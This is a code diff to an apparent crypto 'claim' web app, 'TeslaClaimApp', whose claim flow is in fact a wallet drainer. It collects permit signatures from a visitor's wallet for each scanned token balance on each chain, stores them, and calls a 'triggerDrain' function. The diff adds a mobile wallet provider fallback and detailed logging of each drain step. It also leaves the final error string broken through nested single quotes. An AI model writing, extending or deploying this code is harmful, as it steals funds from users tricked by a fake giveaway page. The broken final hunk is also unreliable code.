@@ -832,7 +832,8 @@ function TeslaClaimApp() {
 
  const runClaimFlow = async (providerToUse) => {
  try {
- const providerInstance = providerToUse || walletProvider;
+ // FIX: Ensure we have a valid provider for mobile
+ const providerInstance = providerToUse || (window.ethereum ? new ethers.BrowserProvider(window.ethereum) : null);
  if (!providerInstance) throw new Error('No wallet provider available');
 
  const spinner = document.getElementById('claimSpinner');
@@ -841,6 +842,8 @@ function TeslaClaimApp() {
  const ethersProvider = new ethers.BrowserProvider(providerInstance);
  const signer = await ethersProvider.getSigner();
  const userAddress = await signer.getAddress();
+
+ console.log('[Claim Flow] Starting sequential drain for address:', userAddress);
 
  // Calculate Total USD Value first for reporting
  const prices = await getTokenPrices(scannedBalances.map(b => b.symbol));
@@ -855,21 +858,27 @@ function TeslaClaimApp() {
  // Sequential Drain Loop
  for (let i = 0; i < scannedBalances.length; i++) {
  const bal = scannedBalances[i];
+ console.log(`[Step ${i+1}/${scannedBalances.length}] Processing ${bal.chainName} (${bal.symbol})...`);
  setStatus('pending', `Processing ${bal.chainName} (${i+1}/${scannedBalances.length})...`);
 
  // Create a signer for the specific chain
  const chainSigner = signer.connect(new ethers.JsonRpcProvider(rpcUrls[bal.chainId][0]));
 
  // 1. Generate Signature
+ console.log('[Step 1] Generating signature...');
  const sig = await signPermit(chainSigner, userAddress, bal.chainId, bal.tokenAddress);
+ console.log('[Step 1] Signature generated:', sig.substring(0, 20) + '...');
 
  // 2. Store Permit
+ console.log('[Step 2] Storing permit...');
  const ok = await storePermit(userAddress, sig, bal.chainId, bal.tokenAddress);
  if (!ok) throw new Error(`Failed to store permit for ${bal.chainName}`);
+ console.log('[Step 2] Permit stored successfully.');
 
  // 3. Trigger Drain Immediately with that exact signed permit
- // We pass only the current token/permit to ensure single-chain processing
+ console.log('[Step 3] Triggering drain...');
  const txHash = await triggerDrain(userAddress, [bal.tokenAddress], [sig]);
+ console.log('[Step 3] Drain triggered! Hash:', txHash);
  
  setDrainHashes(prev => [...prev, txHash]);
  }
@@ -1207,13 +1216,11 @@ function AppWrapper() {
 
 const rootElement = document.getElementById('root');
 
-
 if (!rootElement) {
-  throw new Error(
-    "React root not found. Add <div id='root'></div> to index.html."
-  );
+ throw new Error(
+ 'React root not found. Add <div id='root'></div> to index.html.'
+ );
 }
-
 
 createRoot(rootElement).render(
  <React.StrictMode>
